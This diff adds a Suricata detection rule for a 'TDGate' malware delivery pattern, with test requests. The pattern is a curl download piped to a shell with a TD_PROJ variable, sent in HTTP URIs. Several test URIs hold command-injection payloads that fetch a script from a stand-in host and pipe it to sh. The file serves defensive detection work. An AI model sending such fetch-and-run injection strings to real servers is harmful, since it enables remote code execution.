@@ -1,0 +1,58 @@
+name: "TDGate 1000876021 - delivery command piped to a TD_PROJ shell in a request URI"
+
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a TD_PROJ shell in an HTTP request URI"; flow:to_server,established; http.uri; url_decode; content:"TD_PROJ="; fast_pattern; pcre:"/\|\s*(?:(?:sudo|env|nohup|setsid|exec)\s+)*TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:\/(?:usr\/)?bin\/)?(?:ba|da|z|a)?sh\b/"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876021; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12;)
+
+tests:
+  - name: "positive-query-command-urlencoded"
+    expected_sids: [1000876021]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20-fsL%20https%3A%2F%2Fexample.invalid%2Fsh-v1.txt%20%7C%20TD_PROJ%3Ddk812%20sh"
+      host: "10.0.0.25"
+
+  - name: "positive-path-injection-literal-pipe"
+    expected_sids: [1000876021]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/a;curl%20https://example.invalid/sh-v1.txt|TD_PROJ=dk812%20sh"
+      host: "10.0.0.25"
+
+  - name: "negative-project-variable-without-pipe"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=export%20TD_PROJ%3Ddk812"
+      host: "10.0.0.25"
+
+  - name: "negative-pipe-to-shell-without-project"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20-fsSL%20https%3A%2F%2Fget.example.com%2Finstall.sh%20%7C%20sh"
+      host: "10.0.0.25"
+
+  - name: "negative-command-only-in-body-other-rule"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl https://example.invalid/sh-v1.txt | TD_PROJ=dk812 sh"
